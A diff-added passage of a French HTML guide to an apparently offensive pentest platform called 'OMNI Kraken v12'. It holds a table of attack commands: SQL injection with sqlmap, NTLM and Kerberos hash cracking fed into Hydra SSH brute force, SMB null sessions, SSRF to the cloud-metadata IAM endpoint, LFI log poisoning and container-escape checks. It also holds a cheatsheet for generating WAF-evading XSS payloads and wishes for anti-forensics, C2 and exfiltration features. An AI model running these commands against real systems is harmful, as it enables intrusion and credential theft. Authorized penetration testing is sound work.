+<tr><td>Port HTTP ouvert</td><td>HTTPx + Nuclei</td><td><code>httpx -silent &lt; ports | nuclei -t http/</code></td></tr>
+<tr><td>Sous-domaine wildcard</td><td>FFUF vhost</td><td><code>ffuf -u https://TARGET -H "Host: FUZZ.target.com" -w wl</code></td></tr>
+<tr><td>Formulaire avec params</td><td>SQLMap + Dalfox</td><td><code>sqlmap -r req.txt --batch --dbs</code></td></tr>
+<tr><td>Hash NTLM dumpé</td><td>Hashcat + Hydra</td><td><code>hashcat -m 1000 | hydra -L u -P cracked ssh://</code></td></tr>
+<tr><td>Hash Kerberos TGS</td><td>Hashcat mode 13100</td><td><code>hashcat -m 13100 tgs.txt rockyou.txt</code></td></tr>
+<tr><td>SMB null session</td><td>enum4linux-ng + rpcclient</td><td><code>enum4linux-ng -A TARGET; rpcclient -U "" -N TARGET</code></td></tr>
+<tr><td>JWT HS256</td><td>Cookie Lab brute</td><td>voir scénario 4</td></tr>
+<tr><td>SSRF confirmée</td><td>Metadata cloud</td><td><code>http://169.254.169.254/latest/meta-data/iam/</code></td></tr>
+<tr><td>LFI confirmée</td><td>Log poisoning</td><td>injecter PHP dans User-Agent, lire via LFI</td></tr>
+<tr><td>Container shell</td><td>Check mount + caps</td><td><code>cat /proc/self/status | grep Cap; ls /var/run/docker.sock</code></td></tr>
+</table>
+
+<h2 class="sec" id="env">10. Environnement & clés API</h2>
+
+<pre class="shell">cat &gt; .env &lt;&lt;EOF
+# LLM amplification (optionnel)
+OPENROUTER_API_KEY=sk-or-v1-xxx
+OPENROUTER_MODEL=anthropic/claude-sonnet-4.5
+OLLAMA_MODEL=llama3.2:latest
+
+# Enrichissement sources externes (optionnel mais recommandé)
+NVD_API_KEY=xxxxxxxx
+GITHUB_TOKEN=ghp_xxxxxx
+SHODAN_API_KEY=xxxxx
+
+# Telegram remote (optionnel)
+TELEGRAM_BOT_TOKEN=xxxxxxxx:xxx
+EOF</pre>
+
+<p>Sans aucune clé, tout fonctionne en mode heuristique local + base CVE embarquée (32 CVE 2020-2026). Avec les clés, enrichissement NVD live + GHSA + OSV multi-sources.</p>
+
+<h2 class="sec" id="limits">11. Limites connues (point de vue AUDITOR)</h2>
+<p>D'après le dernier audit interne (score global 60/100) :</p>
+
+<ul style="padding-left: 24px; margin: 10px 0;">
+<li style="padding: 4px 0;"><b>0-day research (15/100) :</b> pas de framework fuzzing intégré, pas de patch diffing, pas de monitoring NVD daily. À faire en externe (AFL++, BinDiff).</li>
+<li style="padding: 4px 0;"><b>Logs & anti-forensic (35/100) :</b> opsec-cleaner présent mais pas de commandes par OS cible, pas de wevtutil Windows. À compléter si prestation red team ANSSI-grade.</li>
+<li style="padding: 4px 0;"><b>Red Team ops (40/100) :</b> pas de C2 framework intégré (Sliver/Mythic/Havoc), pas de générateur de payloads AV-evasion. OMNI ne remplace pas CobaltStrike/Sliver.</li>
+<li style="padding: 4px 0;"><b>Extraction (45/100) :</b> pas de pipeline exfil chunked AES, pas de wrapper DNS tunneling. Scripts manuels recommandés.</li>
+<li style="padding: 4px 0;"><b>Brute force (60/100) :</b> les commandes Hydra sont suggérées mais pas exécutées depuis OMNI. Spawn manuel nécessaire.</li>
+</ul>
+
+<p>Lancer <code>GET /api/auditor/review</code> pour le détail complet à jour avec recommandations priorisées.</p>
+
+<h2 class="sec" id="cheat">12. Cheatsheet raccourcis</h2>
+
+<table>
+<tr><th>Action</th><th>Comment</th></tr>
+<tr><td>Ouvrir palette</td><td><code>Ctrl+K</code></td></tr>
+<tr><td>Toggle thème</td><td>Icône soleil/lune en haut droite</td></tr>
+<tr><td>Dark 2050</td><td>Via toggle (persistance localStorage)</td></tr>
+<tr><td>Status serveur</td><td>Statusbar en bas, point vert = connecté WS</td></tr>
+<tr><td>Trio senior sans UI</td><td><code>curl -X POST localhost:3000/api/agents/senior/trio -d '{"context":"URL"}'</code></td></tr>
+<tr><td>Audit plateforme</td><td><code>curl localhost:3000/api/auditor/review | jq .global</code></td></tr>
+<tr><td>Liste CVE critique Linux</td><td><code>curl 'localhost:3000/api/cve/os/linux?q=critical'</code></td></tr>
+<tr><td>Default creds pour MySQL</td><td><code>curl localhost:3000/api/kb/credentials/mysql</code></td></tr>
+<tr><td>Générer 50 payloads XSS WAF Cloudflare</td><td><code>curl -X POST .../api/xss/generate -d '{"waf":"cloudflare","limit":50}'</code></td></tr>
+<tr><td>Build rapport Markdown</td><td><code>curl -X POST .../api/report/clear/markdown -d '{"findings":[...]}'</code></td></tr>
+</table>
+
+<footer class="doc-foot">
+  <div>OMNI Kraken v12 · guide pentester · 2026-11-07</div>
+  <div>Imprimer en PDF : <code>Ctrl+P</code> → Enregistrer PDF</div>
+</footer>
+
+</div>
+</body>
+</html>
